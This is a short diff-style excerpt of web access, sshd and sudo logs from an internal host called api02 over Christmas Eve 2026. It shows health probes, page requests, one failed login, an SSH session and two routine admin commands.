+10.40.3.37 - - [24/Dec/2026:23:34:15 +0530] "GET /app/home HTTP/1.1" 304 4963 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:23:35:07 +0530] "GET /status HTTP/1.1" 200 17099 "-" "kube-probe/1.31"
+10.40.3.72 - - [24/Dec/2026:23:35:28 +0530] "GET /static/bundle.js HTTP/1.1" 204 18529 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.1.207 - - [24/Dec/2026:23:36:11 +0530] "GET /static/bundle.js HTTP/1.1" 304 6867 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:23:40:07 +0530] "GET /status HTTP/1.1" 200 11756 "-" "kube-probe/1.31"
+10.40.0.9 - - [24/Dec/2026:23:45:07 +0530] "GET /status HTTP/1.1" 200 4018 "-" "kube-probe/1.31"
+Dec 24 23:46:14 api02 sshd[29765]: Accepted publickey for vsharma from 10.40.9.20 port 55852 ssh2: ED25519 SHA256:dummy2115
+10.40.2.32 - - [24/Dec/2026:23:47:03 +0530] "GET /app/home HTTP/1.1" 302 15601 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.6.210 - - [24/Dec/2026:23:49:01 +0530] "GET /api/v3/files/list?dir=shared HTTP/1.1" 302 9206 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+10.40.0.9 - - [24/Dec/2026:23:50:07 +0530] "GET /status HTTP/1.1" 200 19969 "-" "kube-probe/1.31"
+Dec 24 23:52:02 api02 sudo: ljoseph : TTY=pts/2 ; PWD=/home/ljoseph ; USER=root ; COMMAND=/usr/bin/df -h
+10.40.0.9 - - [24/Dec/2026:23:55:07 +0530] "GET /status HTTP/1.1" 200 19774 "-" "kube-probe/1.31"
+10.40.4.164 - - [24/Dec/2026:23:57:58 +0530] "POST /api/v3/login HTTP/1.1" 401 4039 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 24 23:59:27 api02 sudo: ljoseph : TTY=pts/1 ; PWD=/home/ljoseph ; USER=root ; COMMAND=/usr/bin/less /var/log/nginx/error.log
+10.40.6.243 - - [24/Dec/2026:23:59:37 +0530] "GET /api/v3/tickets?status=open HTTP/1.1" 404 10600 "-" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64) Firefox/129.0"
+Dec 25 00:13:14 api02 sshd[29765]: pam_unix(sshd:session): session closed for user vsharma
